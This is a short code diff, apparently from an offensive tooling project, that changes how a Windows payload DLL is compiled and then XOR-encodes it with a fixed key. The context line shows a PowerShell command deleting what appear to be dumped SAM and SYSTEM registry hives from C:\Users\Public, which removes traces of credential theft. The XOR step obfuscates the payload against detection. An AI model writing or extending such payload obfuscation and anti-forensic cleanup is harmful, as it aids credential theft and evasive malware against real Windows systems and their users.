@@ -31,7 +31,8 @@ Remove-Item C:\Users\Public\~m.*, C:\Users\Public\~sam.save, C:\Users\Public\~sy
 
 
 def build():
-    subprocess.run(['x86_64-w64-mingw32-gcc', '-shared', '-o', 'payload/payload.dll', 'payload/payload.c', '-s'], check=True)
+    import payload_build
+    payload_build.build()
     data = open('payload/payload.dll', 'rb').read()
     key = 0x3C
     enc = bytes(b ^ key for b in data)
